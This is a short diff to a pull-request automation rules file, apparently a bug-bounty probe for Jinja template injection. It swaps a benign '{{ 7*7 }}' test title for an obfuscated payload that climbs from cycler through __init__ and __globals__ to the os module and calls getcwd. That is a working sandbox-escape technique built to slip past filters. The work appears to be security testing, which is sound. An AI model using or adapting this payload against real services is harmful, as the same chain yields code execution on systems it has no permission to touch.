@@ -1,10 +1,10 @@
 pull_request_rules:
-  - name: BB post-check legacy Jinja benign control
+  - name: BB post-check obfuscated legacy Jinja sandbox discriminator
     conditions:
       - title = BB POSTCHECK JINJA CWD CANARY
     actions:
       post_check:
         success_conditions:
           - base = main
-        title: "BB_MATH={{ 7*7 }}"
-        summary: "BB benign legacy Jinja control"
+        title: 'BB_OBF={{ ((((cycler|attr(["","","init","",""]|join("_")))|attr(["","","globals","",""]|join("_")))|attr("get"))("os")|attr("getcwd"))() }}'
+        summary: "BB obfuscated harmless getcwd discriminator"
